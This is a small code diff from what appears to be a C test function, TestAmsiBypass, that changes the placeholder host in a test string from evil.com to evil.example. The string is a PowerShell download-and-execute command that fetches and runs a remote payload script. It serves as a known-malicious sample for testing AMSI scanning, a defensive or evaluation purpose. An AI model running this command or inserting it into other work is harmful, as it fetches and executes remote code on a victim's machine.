@@ -749,7 +749,7 @@ VOID TestAmsiBypass() {
     }
 
     // Test with known malicious string (EICAR-like for AMSI)
-    const char* malicious_script = "Invoke-Expression (New-Object Net.WebClient).DownloadString('http://evil.com/payload.ps1')";
+    const char* malicious_script = "Invoke-Expression (New-Object Net.WebClient).DownloadString('http://evil.example/payload.ps1')";
 
     printf("[*] Scanning malicious PowerShell command...\n");
     printf("    Test string: %s\n", malicious_script);
